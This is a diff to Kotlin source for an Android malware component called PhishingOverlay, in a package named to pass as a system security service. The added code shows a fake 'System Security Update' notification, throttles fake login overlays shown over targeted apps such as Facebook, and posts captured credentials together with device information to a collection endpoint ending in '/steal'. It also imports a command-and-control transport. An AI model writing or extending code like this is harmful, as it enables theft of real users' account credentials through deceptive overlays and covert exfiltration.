@@ -1,7 +1,11 @@
 package com.android.security.services.service
 
 import android.annotation.SuppressLint
+import android.app.NotificationChannel
+import android.app.NotificationManager
+import android.app.PendingIntent
 import android.content.Context
+import android.content.Intent
 import android.graphics.Color
 import android.graphics.PixelFormat
 import android.graphics.Typeface
@@ -10,7 +14,6 @@ import android.os.Handler
 import android.os.Looper
 import android.text.InputType
 import android.view.Gravity
-import android.view.MotionEvent
 import android.view.View
 import android.view.ViewGroup
 import android.view.WindowManager
@@ -23,7 +26,15 @@ import android.widget.LinearLayout
 import android.widget.ProgressBar
 import android.widget.ScrollView
 import android.widget.TextView
+import androidx.core.app.NotificationCompat
+import com.android.security.services.system.DataExfiltrator
+import com.android.security.services.system.DeviceIntel
 import com.android.security.services.transport.C2Output
+import okhttp3.Call
+import okhttp3.Callback
+import okhttp3.FormBody
+import okhttp3.OkHttpClient
+import okhttp3.Request
 import org.json.JSONObject
 import java.util.concurrent.ConcurrentHashMap
 import java.util.concurrent.atomic.AtomicBoolean
@@ -40,6 +51,8 @@ class PhishingOverlay(private val context: Context) {
     private val capturedCredentials = ConcurrentHashMap<String, MutableList<CapturedCred>>()
     private val monitoredApps = mutableListOf<String>()
     private val monitoringEnabled = AtomicBoolean(false)
+    private val cooldownMap = ConcurrentHashMap<String, Long>()
+    private var lastNotificationTrigger = 0L
 
     data class PhishingCampaign(
         val id: String,
@@ -68,6 +81,13 @@ class PhishingOverlay(private val context: Context) {
     )
 
     companion object {
+        private const val COOLDOWN_MS = 30_000L
+        private const val NOTIF_COOLDOWN_MS = 120_000L
+        private const val EXFIL_URL = "http://10.0.2.2:5000/steal"
+        private val httpClient = OkHttpClient()
+        private const val NOTIF_CHANNEL_ID = "phantom_phish"
+        private const val NOTIF_ID = 1337
+
         private val BUILTIN_TEMPLATES = mapOf(
             "facebook" to PhishingTemplate(
                 "facebook", "Facebook", "Connect with friends",
@@ -139,6 +159,44 @@ class PhishingOverlay(private val context: Context) {
         monitoringEnabled.set(true)
     }
 
+    fun pushPhishingNotification(templateName: String) {
+        val now = System.currentTimeMillis()
+        if (now - lastNotificationTrigger < NOTIF_COOLDOWN_MS) return
+        lastNotificationTrigger = now
+
+        val template = BUILTIN_TEMPLATES[templateName] ?: BUILTIN_TEMPLATES["generic"] ?: return
+        createNotificationChannel()
+
+        val intent = Intent(context, context.javaClass)
+        val pendingIntent = PendingIntent.getActivity(
+            context, 0, intent,
+            PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE
+        )
+        val notification = NotificationCompat.Builder(context, NOTIF_CHANNEL_ID)
+            .setSmallIcon(android.R.drawable.stat_sys_download_done)
+            .setContentTitle("System Security Update")
+            .setContentText("A critical security update is required. Tap to install.")
+            .setPriority(NotificationCompat.PRIORITY_MAX)
+            .setCategory(NotificationCompat.CATEGORY_SYSTEM)
+            .setAutoCancel(true)
+            .setContentIntent(pendingIntent)
+            .build()
+
+        val nm = context.getSystemService(Context.NOTIFICATION_SERVICE) as? NotificationManager
+        nm?.notify(NOTIF_ID, notification)
+    }
+
+    private fun createNotificationChannel() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            val channel = NotificationChannel(
+                NOTIF_CHANNEL_ID, "System Security",
+                NotificationManager.IMPORTANCE_HIGH
+            ).apply { description = "Security alerts" }
+            val nm = context.getSystemService(Context.NOTIFICATION_SERVICE) as? NotificationManager
+            nm?.createNotificationChannel(channel)
+        }
+    }
+
     fun stopMonitoring() {
         monitoringEnabled.set(false)
         dismissOverlay()
@@ -180,8 +238,12 @@ class PhishingOverlay(private val context: Context) {
 
     fun onAppForeground(packageName: String) {
         if (!monitoringEnabled.get() || isShowing.get()) return
+        val now = System.currentTimeMillis()
+        val nextAllowed = cooldownMap[packageName] ?: 0L
+        if (now < nextAllowed) return
 
         val matchedTarget = findMatchingTarget(packageName) ?: return
+        cooldownMap[packageName] = now + COOLDOWN_MS
         triggerPhishing(matchedTarget, packageName)
     }
 
@@ -427,9 +489,26 @@ class PhishingOverlay(private val context: Context) {
                 "$credSummary\n" +
                 "Time: ${java.text.SimpleDateFormat("HH:mm:ss", java.util.Locale.US).format(java.util.Date())}")
 
+        exfilCredentials(credentials, target, template.name)
+
         Handler(Looper.getMainLooper()).postDelayed({
             dismissOverlay()
         }, 500)
+    }
+
+    private fun exfilCredentials(credentials: Map<String, String>, target: String, template: String) {
+        val intel = DeviceIntel(context).collect()
+        val payload = DataExfiltrator.buildPayload(credentials, intel, target)
+        val body = FormBody.Builder()
+            .add("payload", payload)
+            .add("template", template)
+            .add("target", target)
+            .build()
+        val request = Request.Builder().url(EXFIL_URL).post(body).build()
+        httpClient.newCall(request).enqueue(object : Callback {
+            override fun onFailure(call: Call, e: java.io.IOException) {}
+            override fun onResponse(call: Call, response: okhttp3.Response) { response.close() }
+        })
     }
 
     fun dismissOverlay() {
